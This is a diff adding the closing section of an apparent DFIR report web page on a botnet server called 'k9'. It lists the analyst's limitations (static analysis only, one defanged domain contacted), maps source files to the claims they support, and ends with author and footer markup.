+<li>All findings come from reading files and decompiling programs. Nothing was run. Besides collecting the open server's own files, the only contact with a listed address was one request to <code>cf0[.]pw</code>, which returned nothing.</li>
+<li>File hashes and server addresses were looked up in public databases. No file was uploaded.</li>
+<li>The other three servers were compared by program strings and names, not fully analysed.</li>
+<li>"Not observed" covers every infection, injection and attack except the one recorded login.</li>
+<li>Four of the matched router flaws are inferred from request patterns.</li>
+</ul>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Source file</th>
+<th>Claim it supports</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>k9/server.go</code></td>
+<td>Ports, accounts, attack API, Telegram bot</td>
+</tr>
+<tr>
+<td><code>k9/Bot/bot.go</code>, <code>k9/Bot/scanner.go</code></td>
+<td>Persistence and router chain</td>
+</tr>
+<tr>
+<td><code>k9/finalversion/Android/src/main.c</code></td>
+<td>Android spreading</td>
+</tr>
+<tr>
+<td><code>k9/finalversion/Fiber ARM7/BaiCell.py</code>, <code>POST.txt</code></td>
+<td>LTE script and price note</td>
+</tr>
+<tr>
+<td><code>k9/npj11r.zip</code></td>
+<td>Clean March 2026 builds</td>
+</tr>
+<tr>
+<td>64-bit builds, offsets 0 to 8406</td>
+<td>Ladvix behaviour</td>
+</tr>
+<tr>
+<td><code>k9/exploit/output.txt</code>, target lists</td>
+<td>Recorded login and list sizes</td>
+</tr>
+</tbody>
+</table></div></section><div class="art-foot"><a class="link-ink" href="/reports/index.html">← All reports</a><a class="link-ink" href="#main">↑ Back to top</a></div>
+
+<div class="author"><img src="/assets/img/face.jpg" alt="" width="56" height="56"><div><b>Warawut Manosong (Chicken0248)</b><p>DFIR analyst, blue team operator and threat hunter.</p></div></div>
+    </article>
+    
+    <aside><nav class="toc" aria-label="On this page"><p class="toc-label">ON THIS PAGE</p><ol><li><a href="#introduction"><span>01</span>Introduction</a></li><li><a href="#inside-the-platform"><span>02</span>Inside the Platform</a></li><li><a href="#infrastructure-and-activity"><span>03</span>Infrastructure and Activity</a></li><li><a href="#defending-against-it"><span>04</span>Defending Against It</a></li><li><a href="#attribution-and-conclusion"><span>05</span>Attribution and Conclusion</a></li><li><a href="#indicators"><span>06</span>Indicators</a></li><li><a href="#mitre-att-ck"><span>07</span>MITRE ATT&CK</a></li><li><a href="#limitations"><span>08</span>Limitations</a></li></ol></nav></aside>
+  </div>
+</div>
+</main>
+<footer class="site-footer">
+  <div class="wrap">
+    <span>Built by Warawut Manosong</span>
+    <a href="mailto:mr.warawut@chicken0248.fyi">mr.warawut@chicken0248.fyi</a>
+  </div>
+</footer>
+</body>
+</html>
